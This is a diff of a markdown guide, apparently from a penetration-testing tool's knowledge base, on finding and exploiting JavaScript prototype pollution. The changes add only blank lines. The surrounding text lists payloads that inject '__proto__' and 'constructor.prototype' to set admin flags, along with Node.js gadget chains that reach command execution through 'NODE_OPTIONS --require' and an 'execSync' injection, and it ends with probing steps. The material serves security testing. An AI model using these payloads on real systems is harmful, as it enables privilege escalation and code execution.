@@ -38,6 +38,7 @@ Prototype pollution corrupts shared object prototypes (`Object.prototype`, `Arra
 - Cookie/session manipulation if app reads config from polluted defaults
 
 **Payload Shapes**
+
 ```json
 {"__proto__": {"isAdmin": true}}
 {"constructor": {"prototype": {"isAdmin": true}}}
@@ -45,6 +46,7 @@ Prototype pollution corrupts shared object prototypes (`Object.prototype`, `Arra
 ```
 
 **URL-encoded (qs-style)**
+
 ```
 ?__proto__[isAdmin]=true
 ?constructor[prototype][isAdmin]=true
@@ -61,6 +63,7 @@ Prototype pollution corrupts shared object prototypes (`Object.prototype`, `Arra
 
 **RCE Gadget Chains (Node.js)**
 Pollute properties consumed by child_process, template engines, or require paths:
+
 ```json
 {"__proto__": {"shell": "/proc/self/exe", "argv0": "node", "NODE_OPTIONS": "--require /tmp/evil.js"}}
 {"__proto__": {"outputFunctionName": "x;process.mainModule.require('child_process').execSync('id')//"}}
@@ -86,9 +89,11 @@ Gadget availability depends on package versions — enumerate `node_modules` in 
 
 1. **Identify merge points** — Search for extend/merge/defaults/deep copy on user-controlled objects
 2. **Baseline probe** — Inject benign pollution marker:
+
    ```json
    {"__proto__": {"strixPolluted": "yes"}}
    ```
+
    Verify via response behavior, error messages, or follow-up request reading shared state
 3. **Shape variants** — Test `__proto__`, `constructor.prototype`, nested bracket notation
 4. **Channel matrix** — JSON body, query string, multipart, WebSocket for same endpoint
